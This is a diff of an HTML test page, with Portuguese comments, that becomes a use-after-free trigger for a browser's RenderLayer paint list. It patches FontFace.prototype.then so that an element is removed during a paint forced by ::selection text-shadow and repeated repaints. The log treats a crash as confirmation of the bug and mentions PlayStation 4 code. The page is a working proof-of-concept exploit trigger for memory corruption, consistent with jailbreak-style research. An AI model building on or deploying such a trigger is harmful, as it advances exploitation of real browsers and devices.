@@ -2,174 +2,443 @@
 <html lang="pt-BR">
 <head>
 <meta charset="utf-8">
-<title>Isolate V1 / V2</title>
+<title>UAF Test - RenderLayer paintList</title>
+<style>
+  html, body { margin: 0; padding: 0; background: #000; color: #eee;
+               font-family: monospace; font-size: 14px; overflow: hidden; }
+
+  /* ---- Barra de controles (topo) ---- */
+  #controls {
+    position: fixed; top: 0; left: 0; right: 0;
+    background: #111; padding: 8px; z-index: 10000;
+    border-bottom: 2px solid #0f0;
+    text-align: center;
+  }
+  #controls button {
+    padding: 10px 18px; margin: 4px;
+    font-family: monospace; font-size: 15px; font-weight: bold;
+    cursor: pointer; background: #333; color: #fff;
+    border: 2px solid #666; border-radius: 4px;
+  }
+  #controls button.primary { background: #004488; border-color: #00aaff; }
+  #controls button.danger  { background: #880000; border-color: #ff4444; }
+  #controls button:hover   { filter: brightness(1.3); }
+  #controls button:active  { transform: scale(0.97); }
+
+  /* ---- Log on-screen (fixed overlay) ---- */
+  #log {
+    position: fixed; top: 70px; left: 0; right: 0;
+    height: 200px; background: #000; color: #0f0;
+    padding: 8px 12px; font-size: 12px; line-height: 1.4;
+    overflow-y: auto; z-index: 9999;
+    border-bottom: 2px solid #0f0;
+    white-space: pre-wrap; word-break: break-all;
+  }
+  #log .err { color: #ff4444; }
+  #log .warn { color: #ffaa00; }
+  #log .ok { color: #00ff88; }
+
+  /* ---- Palco dos testes ---- */
+  #stage {
+    position: fixed; top: 280px; left: 0; right: 0; bottom: 0;
+    padding: 16px; overflow: auto; background: #1a1a1a;
+  }
+
+  /* ---- DOM do teste (criado dinamicamente) ---- */
+  .test-container {
+    position: relative; z-index: 1; isolation: isolate;
+    width: 420px; height: 210px;
+    border: 3px solid #0f0; background: #2a2a2a; margin: 8px;
+  }
+  .test-victim {
+    position: absolute; z-index: -1;
+    top: 10px; left: 10px; width: 120px; height: 70px;
+    background: crimson; color: #fff; padding: 6px;
+    box-sizing: border-box;
+  }
+  .test-painter {
+    position: absolute; z-index: -2;
+    top: 75px; left: 100px; width: 240px; height: 90px;
+    background: royalblue; color: #fff; padding: 6px;
+    box-sizing: border-box;
+  }
+  .test-painter::selection {
+    background: yellow; color: black;
+    text-shadow: 2ch 0 0 black;
+  }
+</style>
 </head>
 <body>
+
+<div id="controls">
+  <button id="btn-a" class="primary">Test A: FontFace.then + font.load()</button>
+  <button id="btn-b" class="primary">Test B: FontFace.then + document.fonts.load()</button>
+  <button id="btn-c" class="primary">Test C: Ambos + m&#250;ltiplas fontes</button>
+  <button id="btn-d">Test D: Baseline manual</button>
+  <button id="btn-reset" class="danger">RESET</button>
+</div>
+
+<div id="log"></div>
 <div id="stage"></div>
-<div id="buttons"></div>
-<pre id="log"></pre>
 
 <script>
-'use strict';
+(function() {
+  'use strict';
 
-const logEl = document.getElementById('log');
-const buttonsDiv = document.getElementById('buttons');
-const stageEl = document.getElementById('stage');
+  var STAGE = document.getElementById('stage');
+  var LOG   = document.getElementById('log');
 
-function log(msg, cls) {
-  const span = document.createElement('span');
-  if (cls) span.className = cls;
-  span.textContent = msg + '\n';
-  logEl.appendChild(span);
-  logEl.scrollTop = logEl.scrollHeight;
-}
-
-function makeContext(id) {
-  const fontName = 'iso_font_' + id;
-
-  const target = document.createElement('div');
-  target.textContent = 'TEST';
-  target.style.fontFamily = fontName;
-  stageEl.appendChild(target);
-
-  const face = new FontFace(fontName, 'local("Helvetica")');
-  document.fonts.add(face);
-
-  const ctx = {
-    id,
-    fontName,
-    target,
-    face,
-    getterFired: false,
-    fireStack: null,
-    origThen: null,
-    styleEls: [],
-    animations: [],
-
-    installGetter() {
-      // Nota: 'then' é herdado de Promise.prototype, então este descritor
-      // costuma ser undefined. Mantido para preservar o comportamento original.
-      ctx.origThen = Object.getOwnPropertyDescriptor(FontFace.prototype, 'then');
-      Object.defineProperty(FontFace.prototype, 'then', {
-        configurable: true,
-        get() {
-          if (!ctx.getterFired) {
-            ctx.getterFired = true;
-            try { ctx.fireStack = (new Error()).stack || ''; } catch (e) {}
-            log('  > THEN GETTER FIRED', 'ok');
-          }
-          return undefined;
-        }
-      });
-    },
-
-    materializeFace() {
-      try { void ctx.face.loaded; } catch (e) {}
-    },
-
-    addStyle(text) {
-      const s = document.createElement('style');
-      s.textContent = text;
-      document.head.appendChild(s);
-      ctx.styleEls.push(s);
-    },
-
-    cleanup() {
-      try {
-        if (ctx.origThen) Object.defineProperty(FontFace.prototype, 'then', ctx.origThen);
-        else delete FontFace.prototype.then;
-      } catch (e) {}
-      for (const anim of ctx.animations) {
-        try { anim.cancel(); } catch (e) {}
-      }
-      for (const s of ctx.styleEls) {
-        try { s.remove(); } catch (e) {}
-      }
-      try { document.fonts.delete(ctx.face); } catch (e) {}
-      try { ctx.target.remove(); } catch (e) {}
-    }
+  // ============ Estado global ============
+  var state = {
+    running: false,
+    timers: [],
+    rafs: [],
+    origThenDesc: null,
+    patchedThen: false,
+    patchedProp: false,
+    origGetProp: null
   };
 
-  return ctx;
-}
+  // ============ Log helpers ============
+  function log(msg, cls) {
+    var d = new Date();
+    var t = ('0' + d.getHours()).slice(-2) + ':' +
+            ('0' + d.getMinutes()).slice(-2) + ':' +
+            ('0' + d.getSeconds()).slice(-2) + '.' +
+            ('00' + d.getMilliseconds()).slice(-3);
+    var line = document.createElement('div');
+    line.textContent = '[' + t + '] ' + msg;
+    if (cls) line.className = cls;
+    LOG.appendChild(line);
+    LOG.scrollTop = LOG.scrollHeight;
+  }
+  function clearLog() { LOG.innerHTML = ''; }
 
-function reportGetter(ctx) {
-  if (ctx.getterFired) {
-    log('  > getter fired', 'ok');
-    if (ctx.fireStack) {
-      log('  > stack: ' + ctx.fireStack.split('\n').slice(0, 5).join(' | '), 'info');
+  function addTimer(fn, ms) {
+    var id = setTimeout(fn, ms);
+    state.timers.push(id);
+    return id;
+  }
+  function addRaf(fn) {
+    var id = requestAnimationFrame(fn);
+    state.rafs.push(id);
+    return id;
+  }
+
+  // ============ Reset completo ============
+  function reset() {
+    log('========== RESET ==========', 'warn');
+    state.running = false;
+
+    // Cancela timers
+    for (var i = 0; i < state.timers.length; i++) clearTimeout(state.timers[i]);
+    state.timers = [];
+
+    // Cancela RAFs
+    for (var j = 0; j < state.rafs.length; j++) cancelAnimationFrame(state.rafs[j]);
+    state.rafs = [];
+
+    // Restaura FontFace.prototype.then
+    if (state.patchedThen) {
+      try {
+        if (state.origThenDesc) {
+          Object.defineProperty(FontFace.prototype, 'then', state.origThenDesc);
+        } else {
+          delete FontFace.prototype.then;
+        }
+        log('FontFace.then restored');
+      } catch (e) {
+        log('WARN restoring FontFace.then: ' + e, 'warn');
+      }
+      state.patchedThen = false;
+      state.origThenDesc = null;
     }
-  } else {
-    log('  > getter did NOT fire', 'warn');
-  }
-}
 
-function finish(ctx) {
-  ctx.cleanup();
-}
-
-// V1: WebAnimation + getKeyframes
-function runV1() {
-  const ctx = makeContext('V1_' + Date.now());
-
-  const effect = new KeyframeEffect(ctx.target, [
-    { fontSize: '2ch' },
-    { fontSize: '4ch' }
-  ], { duration: 1000, fill: 'both' });
-
-  const animation = new Animation(effect, document.timeline);
-  animation.pause();
-  ctx.animations.push(animation);
-
-  ctx.installGetter();
-  ctx.materializeFace();
-
-  try {
-    effect.getKeyframes();
-  } catch (e) {
-    log('  > getKeyframes error: ' + e.message, 'warn');
-  }
-
-  reportGetter(ctx);
-  finish(ctx);
-}
-
-// V2: CSSAnimation + getAnimations + getKeyframes
-function runV2() {
-  const ctx = makeContext('V2_' + Date.now());
-
-  const animName = 'anim_' + ctx.id;
-  ctx.addStyle(`@keyframes ${animName} { from { font-size: 2ch; } to { font-size: 4ch; } }`);
-  ctx.target.style.animation = `${animName} 1s linear`;
-
-  ctx.installGetter();
-  ctx.materializeFace();
-
-  try {
-    const anims = ctx.target.getAnimations();
-    if (anims.length) {
-      ctx.animations.push(anims[0]);
-      anims[0].effect.getKeyframes();
+    // Restaura getPropertyValue (se patcheado)
+    if (state.patchedProp) {
+      try {
+        CSSStyleDeclaration.prototype.getPropertyValue = state.origGetProp;
+        log('getPropertyValue restored');
+      } catch (e) {
+        log('WARN restoring getPropertyValue: ' + e, 'warn');
+      }
+      state.patchedProp = false;
+      state.origGetProp = null;
     }
-  } catch (e) {
-    log('  > error: ' + e.message, 'warn');
+
+    // Remove DOM do palco
+    STAGE.innerHTML = '';
+
+    // Limpa sele&#231;&#227;o
+    try { window.getSelection().removeAllRanges(); } catch (e) {}
+
+    log('RESET completo - pronto para pr&#243;ximo teste', 'ok');
   }
 
-  reportGetter(ctx);
-  finish(ctx);
-}
+  // ============ Construir DOM do teste ============
+  function buildStage() {
+    STAGE.innerHTML = '';
 
-// UI
-function addButton(label, cls, handler) {
-  const b = document.createElement('button');
-  if (cls) b.className = cls;
-  b.textContent = label;
-  b.onclick = handler;
-  buttonsDiv.appendChild(b);
-}
+    var container = document.createElement('div');
+    container.className = 'test-container';
 
-addButton('[V1] WebAnimation getKeyframes (fontSize 2ch→4ch)', 'v1', runV1);
-addButton('[V2] CSSAnimation getAnimations + getKeyframes (fontSize 2ch→4ch)', 'v2', runV2);
+    var victim = document.createElement('div');
+    victim.className = 'test-victim';
+    victim.id = 'victim';
+    victim.textContent = 'VICTIM (z:-1)';
+
+    var painter = document.createElement('div');
+    painter.className = 'test-painter';
+    painter.id = 'painter';
+    painter.textContent = 'Painter text (z:-2) com ::selection + text-shadow: 2ch — deve acionar a reentrância durante paint.';
+
+    container.appendChild(victim);
+    container.appendChild(painter);
+    STAGE.appendChild(container);
+
+    return { container: container, victim: victim, painter: painter };
+  }
+
+  // ============ Aplicar seleção no painter ============
+  function applySelection(painter) {
+    try {
+      var range = document.createRange();
+      range.selectNodeContents(painter);
+      var sel = window.getSelection();
+      sel.removeAllRanges();
+      sel.addRange(range);
+      return sel.toString().length;
+    } catch (e) {
+      log('ERROR selection: ' + e, 'err');
+      return 0;
+    }
+  }
+
+  // ============ Patch FontFace.then ============
+  function patchThen(triggerFn) {
+    try {
+      state.origThenDesc = Object.getOwnPropertyDescriptor(FontFace.prototype, 'then');
+      log('FontFace.then original: ' + (state.origThenDesc ? 'defined' : 'undefined'));
+
+      Object.defineProperty(FontFace.prototype, 'then', {
+        get: function() {
+          triggerFn('FontFace.then');
+          if (state.origThenDesc) {
+            if (state.origThenDesc.get) return state.origThenDesc.get.call(this);
+            return state.origThenDesc.value;
+          }
+          return undefined;
+        },
+        configurable: true
+      });
+      state.patchedThen = true;
+      log('FontFace.then getter PATCHED', 'ok');
+      return true;
+    } catch (e) {
+      log('ERROR patching FontFace.then: ' + e, 'err');
+      return false;
+    }
+  }
+
+  // ============ Runner gen&#233;rico ============
+  function runTest(config) {
+    reset();
+    clearLog();
+    log('==========================================', 'ok');
+    log('TEST: ' + config.name, 'ok');
+    log('==========================================', 'ok');
+    state.running = true;
+
+    var els = buildStage();
+    var painter = els.painter;
+    var victimRemoved = false;
+    var triggered = false;
+
+    // Fam&#237;lia de fonte primeiro (para ::selection resolver)
+    painter.style.fontFamily = 'UAFTestFont, monospace';
+
+    // Sele&#231;&#227;o inicial
+    var selLen = applySelection(painter);
+    log('Selection length: ' + selLen);
+
+    // Fun&#231;&#227;o de remo&#231;&#227;o (idempotente)
+    function removeVictim(method) {
+      if (victimRemoved) return;
+      var v = document.getElementById('victim');
+      if (!v) return;
+      v.remove();
+      victimRemoved = true;
+      log('*** VICTIM REMOVED via ' + method + ' ***', 'ok');
+    }
+
+    // Fun&#231;&#227;o de trigger (uma vez s&#243;)
+    function trigger(method) {
+      if (triggered) return;
+      triggered = true;
+      log('*** TRIGGER FIRED via ' + method + ' ***', 'ok');
+      removeVictim(method);
+    }
+
+    // ---- Patch do gatilho ----
+    if (config.patchThen) {
+      patchThen(trigger);
+    }
+
+    // ---- Fontes ----
+    var fonts = [];
+    if (config.numFonts) {
+      for (var i = 0; i < config.numFonts; i++) {
+        var fname = (i === 0) ? 'UAFTestFont' : 'UAFTestFont' + i;
+        var font = new FontFace(
+          fname,
+          'url(https://fonts.gstatic.com/s/inter/v12/UcCO3FwrK3iLTeHuS_fvQtMwCp50KnMw2boKoduKmMEVuLyfAZ9hiA.woff2?nc=' + i + '_' + Date.now() + ')'
+        );
+        document.fonts.add(font);
+        fonts.push(font);
+      }
+      log('Created ' + fonts.length + ' FontFace instances');
+    }
+
+    // ---- Estrat&#233;gia de load ----
+    if (config.strategy === 'font.load' || config.strategy === 'both') {
+      fonts.forEach(function(font, idx) {
+        log('Calling font[' + idx + '].load()...');
+        font.load().then(function() {
+          log('font[' + idx + '].load() resolved');
+        }).catch(function(e) {
+          log('font[' + idx + '].load() rejected: ' + e, 'err');
+        });
+      });
+    }
+
+    if (config.strategy === 'document.fonts.load' || config.strategy === 'both') {
+      setTimeout(function() {
+        if (!state.running) return;
+        log('Calling document.fonts.load("1em UAFTestFont")...');
+        document.fonts.load('1em UAFTestFont').then(function() {
+          log('document.fonts.load resolved');
+        }).catch(function(e) {
+          log('document.fonts.load rejected: ' + e, 'err');
+        });
+      }, 60);
+    }
+
+    // ---- Baseline manual ----
+    if (config.manual) {
+      addTimer(function() {
+        log('Manual: removing victim in 500ms...');
+        addTimer(function() { removeVictim('manual'); }, 500);
+      }, 1500);
+    }
+
+    // ---- Loop de repaints ----
+    var attempts = 0;
+    var MAX_ATTEMPTS = config.maxAttempts || 80;
+
+    function tick() {
+      if (!state.running) return;
+      attempts++;
+
+      if (attempts > MAX_ATTEMPTS) {
+        log('Ticks exhausted (' + MAX_ATTEMPTS + ')');
+        finalize();
+        return;
+      }
+
+      // Toggle para for&#231;ar repaint
+      var c = painter.style.color;
+      painter.style.color = (c === 'rgb(254, 254, 254)') ? 'rgb(255, 255, 255)' : 'rgb(254, 254, 254)';
+
+      // Re-aplicar sele&#231;&#227;o
+      applySelection(painter);
+
+      addRaf(tick);
+    }
+    addRaf(tick);
+
+    // ---- Finalize ----
+    var finalized = false;
+    function finalize() {
+      if (finalized || !state.running) return;
+      finalized = true;
+      state.running = false;
+
+      log('------------------------------------------', 'warn');
+      log('RESULT: triggered=' + triggered + ' | victimRemoved=' + victimRemoved);
+      if (victimRemoved) {
+        log('>>> ATTACK EXECUTED (reentrancy hit) <<<', 'ok');
+        log('    Se n&#227;o houve crash, o c&#243;digo PS4 pode estar P&#211;S-fix.', 'ok');
+      } else {
+        log('>>> NO ATTACK (trigger never fired) <<<', 'warn');
+        log('    Font timing ou ::selection text-shadow n&#227;o dispararam.', 'warn');
+      }
+      log('------------------------------------------', 'warn');
+    }
+
+    // Timeout m&#225;ximo
+    addTimer(finalize, config.timeout || 12000);
+  }
+
+  // ============ Wire up bot&#245;es ============
+  document.getElementById('btn-a').addEventListener('click', function() {
+    runTest({
+      name: 'A - FontFace.then + font.load()',
+      patchThen: true,
+      strategy: 'font.load',
+      numFonts: 1,
+      manual: false
+    });
+  });
+
+  document.getElementById('btn-b').addEventListener('click', function() {
+    runTest({
+      name: 'B - FontFace.then + document.fonts.load()',
+      patchThen: true,
+      strategy: 'document.fonts.load',
+      numFonts: 1,
+      manual: false
+    });
+  });
+
+  document.getElementById('btn-c').addEventListener('click', function() {
+    runTest({
+      name: 'C - Ambos + m&#250;ltiplas fontes',
+      patchThen: true,
+      strategy: 'both',
+      numFonts: 3,
+      manual: false
+    });
+  });
+
+  document.getElementById('btn-d').addEventListener('click', function() {
+    runTest({
+      name: 'D - Baseline manual (control)',
+      patchThen: false,
+      strategy: null,
+      numFonts: 0,
+      manual: true
+    });
+  });
+
+  document.getElementById('btn-reset').addEventListener('click', function() {
+    reset();
+  });
+
+  // ============ Mensagem inicial ============
+  log('Test UAF RenderLayer - pronto.', 'ok');
+  log('Clique em um bot&#227;o acima para iniciar o teste desejado.');
+  log('Ap&#243;s o teste, clique em RESET antes de rodar outro.');
+  log('');
+  log('LEGENDA:');
+  log('  [verde] = sucesso / trigger disparado');
+  log('  [amarelo] = aviso');
+  log('  [vermelho] = erro');
+  log('');
+  log('CRASH = UAF CONFIRMADO.');
+  log('ATTACK EXECUTED sem crash = c&#243;digo p&#243;s-fix ou timing fora da janela.');
+  log('NO ATTACK = trigger n&#227;o disparou (fonte carregou antes do paint).');
+
+})();
 </script>
 </body>
 </html>
